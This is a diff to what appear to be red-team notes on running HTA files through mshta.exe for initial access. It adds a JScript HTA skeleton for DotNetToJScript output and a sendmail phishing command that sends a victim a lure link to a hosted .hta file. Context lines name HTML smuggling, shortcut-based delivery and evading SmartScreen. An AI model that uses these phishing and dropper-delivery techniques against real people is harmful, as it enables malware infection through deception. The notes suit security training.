@@ -10,7 +10,7 @@ An HTA file is executed using `mshta.exe`, which is typically installed along wi
 
 HTA files has the `.hta` extension.
 
-## Executing x64 powershell payload
+# Executing x64 powershell payload - VBscript
 
 ```html
 <html>
@@ -34,7 +34,7 @@ HTA files has the `.hta` extension.
 </html>
 ```
 
-## Checking the architecture and executing powershell payload
+# Checking the architecture and executing powershell payload - VBscript
 
 ```html
 <html>
@@ -64,11 +64,28 @@ HTA files has the `.hta` extension.
 </html>
 ```
 
-## Delivery
+# HTA skeleton for JScript
+
+```html
+<html>
+  <head>
+    <script language="JScript">
+      //Content of DotNetToJScript
+    </script>
+  </head>
+  <body>
+    <script language="JScript">
+      self.close();
+    </script>
+  </body>
+</html>
+```
+
+# Delivery
 
 Different ways to deliver our code:
 
-### Phishing
+## Phishing
 
 By default, Outlook has filetype filtering in order to prevent you from attaching certain files to emails.
 
@@ -87,7 +104,14 @@ Instead of attaching, we can just host the file on a server and send a link to t
 ```
 ![](../images/hta-link.png)
 
-### HTML Smuggling
+
+Or we can just use `sendmail`.
+
+```
+sendmail -f from@domain -t victim@domain -s STMP.SERVER -u "URGENT need help" -m "Pls I need help. This is my need! http://ip/problem.hta"
+```
+
+## HTML Smuggling
 
 It is a discret delivery method of payloads. An attacker can embed a link in an email. When the victim reads the email and visits the webpage, js code will use html smuggling to automatically save the dropper file.
 
@@ -121,7 +145,7 @@ It will be executed once the victim enters to the download folder and execute it
 
 >  **Note**: The binary is marked with MoTW cause is downloaded through a brower. This means that Windows will execute the SmartScreen feature to avoid the binary of beeing executed.
 
-### Evil link
+## Evil link
 
 We can create a shortcut file and store our `.hta` file on a webserver.
 
